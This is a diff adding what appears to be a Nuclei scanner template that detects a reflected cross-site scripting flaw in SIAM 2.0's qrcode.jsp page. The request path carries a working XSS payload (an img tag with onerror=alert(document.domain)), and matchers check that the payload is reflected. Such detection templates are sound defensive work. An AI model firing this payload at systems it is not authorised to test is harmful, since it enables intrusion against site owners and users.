@@ -1,0 +1,29 @@
+id: siam-xss
+info:
+  name: SIAM 2.0 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - siam
+  - convite
+  - xss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/siam-convite/qrcode.jsp?url=1%22%3E%3Cimg%20src=x%20onerror=alert(document.domain)%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <img src=x onerror=alert(document.domain)>
+    - SIAM</a>
+  - type: word
+    part: all
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
